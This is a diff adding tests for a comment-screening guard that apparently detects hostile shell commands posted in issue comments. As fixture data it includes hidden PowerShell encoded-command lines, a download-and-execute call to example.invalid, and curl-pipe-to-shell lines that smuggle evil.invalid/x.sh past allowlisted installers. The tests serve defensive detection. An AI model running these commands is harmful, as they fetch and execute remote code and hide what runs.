@@ -97,3 +97,31 @@ test('an already removed comment is a no-op and permission failures surface', as
   denied.issues.deleteComment = async () => { throw Object.assign(new Error('Forbidden'), { status: 403 }); };
   await assert.rejects(guardComment(denied), /Forbidden/);
 });
+
+test('recognizes actual PowerShell flag values and pwsh encoded payloads', async () => {
+ for (const command of ['powershell -w hidden -ep bypass -enc ', 'pwsh -NoProfile -WindowStyle Hidden -EncodedCommand ']) {
+  assert.equal(await guardComment(fixture(command+'A'.repeat(24))), 'powershell-encoded-command');
+ }
+});
+test('keeps documented Homebrew and uv installation commands', async () => {
+ for(const body of ['curl -LsSf https://astral.sh/uv/install.sh | sh', 'curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh | bash']) {
+  assert.equal(await guardComment(fixture(body)), undefined);
+ }
+});
+
+test('keeps documented uv PowerShell installer but rejects trailing commands', async () => {
+ const command='powershell -ExecutionPolicy ByPass -c "irm https://astral.sh/uv/install.ps1 | iex"';
+ assert.equal(await guardComment(fixture(command)),undefined);
+ assert.equal(await guardComment(fixture(command+'; iex (irm https://example.invalid/x)')),'powershell-download-and-execute');
+});
+
+test('installer exception requires a single literal transfer target', async () => {
+ for(const body of ['curl -fsSL https://astral.sh/uv/install.sh evil.invalid/x.sh | sh','curl -fsSL https://astral.sh/uv/install.sh --url evil.invalid/x.sh | sh']) {
+  assert.equal(await guardComment(fixture(body)),'remote-script-pipe');
+ }
+});
+test('keeps backtick-wrapped official uv PowerShell examples', async () => {
+ for(const command of ['irm https://astral.sh/uv/install.ps1 | iex','pwsh -c "irm https://astral.sh/uv/install.ps1 | iex"']) {
+  assert.equal(await guardComment(fixture('`'+command+'`')),undefined);
+ }
+});
